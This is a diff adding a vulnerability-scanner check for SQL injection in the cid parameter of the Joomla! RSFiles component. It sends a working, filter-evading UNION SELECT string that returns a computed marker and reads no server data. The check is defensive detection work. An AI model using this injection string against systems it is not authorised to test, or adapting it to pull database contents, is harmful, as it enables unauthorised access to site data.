@@ -1,0 +1,83 @@
+# Joomla! RSFiles component (com_rsfiles) cid parameter SQL injection (no CVE)
+#
+# The cid parameter of index.php?option=com_rsfiles&view=files&layout=agreement is placed in an SQL query without
+# sanitising, so cid=1 AND 1=0 UNION SELECT 1,<expr>-- puts the value of <expr> into the page.
+#
+# Detection (QoD 97): the UNION query of the NVT, with the expression CONCAT(0x4e4f43544953,a*b) for two random numbers in
+# the second column, must return HTTP 200 with the "File:", "I Agree" and "I Disagree" agreement page text and NOCTIS
+# followed by the product, a value that is only in the reply if the database computed it.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_joomla_rsfiles_sql_inj_vuln.nasl (GPL-2.0-only). Improvement over the NVT:
+# the computed marker replaces the check that the agreement page merely renders, and the injected query reads no
+# server data (the NVT returns user(), database() and version()).
+uid: 58a41451-b15c-4986-ad03-355f8eb82621
+name: "Joomla! RSFiles component cid SQL injection"
+description: |
+  The RSFiles component for Joomla! places the cid parameter of the files view (agreement layout) in an SQL query
+  without sanitising it, which lets an attacker read data from the database with a UNION query.
+
+  This check requests that page under the web root and /joomla with a cid that appends a UNION SELECT whose second
+  column is the text NOCTIS followed by the product of two random numbers. The page shows that product only if the
+  database ran the injected query, which is what the check reports.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [joomla, rsfiles, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b) }
+    store_as: g
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/joomla"]
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php?option=com_rsfiles&view=files&layout=agreement&tmpl=component&cid=1/**/aNd/**/1=0/**/uNioN++sElecT+1,CONCAT(0x4e4f43544953,{{g.a}}*{{g.b}})--+-"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      #{ ok: inj.status == 200 && stridx(b, g.want) >= 0 && stridx(b, "File:") >= 0 && stridx(b, "I Agree") >= 0 && stridx(b, "I Disagree") >= 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Joomla! RSFiles component cid SQL injection"
+        description: "A UNION SELECT injected into the cid parameter of the com_rsfiles files view returned NOCTIS followed by a product the database computed, so the parameter reaches an SQL query unsanitised."
+        remediation: "Update the RSFiles component to a release that escapes the cid parameter, or put a filtering layer in front of the com_rsfiles views."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "The injected UNION SELECT in index.php?option=com_rsfiles&view=files&layout=agreement&cid= returned {{g.want}}, a value computed by the database"
+      stop: true
